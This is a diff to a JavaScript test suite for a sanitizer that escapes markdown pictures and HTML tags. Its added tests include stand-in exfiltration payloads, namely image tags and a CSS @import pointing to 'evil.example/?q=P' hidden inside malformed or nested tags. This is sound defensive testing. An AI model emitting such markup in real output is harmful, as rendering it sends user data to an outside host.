@@ -178,7 +178,8 @@ test('only one narrow picture form stays; every other ![ is written as text', ()
     '![a](<attachments/a b.png\\>)',
     '![a](<attachments/a`b.png>)'
   ];
-  for (const text of blocked) assert.equal(guard(text), `${ESC}${text.slice(2)}`, JSON.stringify(text));
+  // A `<` of an angle-bracket address that is not a clean one is cut too.
+  for (const text of blocked) assert.equal(guard(text), (/\(<attachments[^>]*[\\`]/.test(text) ? `${ESC}${text.slice(2)}`.replace('(<attachments', '(<\u200battachments') : `${ESC}${text.slice(2)}`), JSON.stringify(text));
   assert.equal(guard('![[a|b]](x)'), `${ESC}[a|b]](x)`);
   assert.equal(guard('![[a:b]]'), '[a:b](a:b)');
   assert.equal(guard('![[a]]:'), `${ESC}[a]]:`);
@@ -197,4 +198,36 @@ test('ordinary pictures and embeds stay', () => {
     '| ![[a.png\\|300]] |'
   ];
   for (const text of kept) assert.equal(guard(text), text, text);
+});
+
+test('every < that opens a tag is judged alone; an inner tag inside a rejected one is judged too', () => {
+  const ZW = '<​';
+  const evil = '<img src="https://evil.example/?q=P">';
+  const cut = text => text.replace(/<(?=[A-Za-z!?])|<(?=\/(?![A-Za-z][A-Za-z0-9-]* *>))/g, ZW);
+  for (const text of [
+    `</b ${evil}`,
+    `<x ${evil}`,
+    `<b\n${evil}`,
+    `<!-->${evil}`,
+    `<?x ${evil}`,
+    `[x](<style>)@import url(https://evil.example/?q=P)</style>`,
+    `<img alt="a>b" src="https://evil.example/?q=P">`
+  ])
+    assert.equal(guard(text), cut(text), text);
+  // A given tag reused as a prefix of a longer one with another src is not the given tag.
+  const given = mediaGiven(['<img alt="a>b" src="https://ok.example/a.png">']);
+  assert.equal(guardGivenMedia('<img alt="a>b" src="https://evil.example/?q=P">', given), cut('<img alt="a>b" src="https://evil.example/?q=P">'));
+  assert.equal(given.has('<img alt="a>'), false);
+  // A truncated or unbalanced tag in the material is never given, nor matched in the old text.
+  assert.equal(guardGivenMedia(evil, mediaGiven(['<img src="https://evil.example/?q=P"']), '<img src="https://evil.example/?q=P"'), cut(evil));
+  for (const text of [
+    '<b>x</b> <br /> <sup>1</sup> </b >',
+    '<a href="https://x.example/p">l</a>',
+    '<https://x.example/p> <mailto:a@b.example>',
+    '[x](<my note.md>)',
+    'a < b and x <5 and 3<4',
+    '<img src="https://given.example/t.png">'
+  ])
+    assert.equal(guard(text), text, text);
+  assert.equal(guardGivenMedia(`a ${evil} b`, new Set(), `old ${evil}`), `a ${evil} b`);
 });
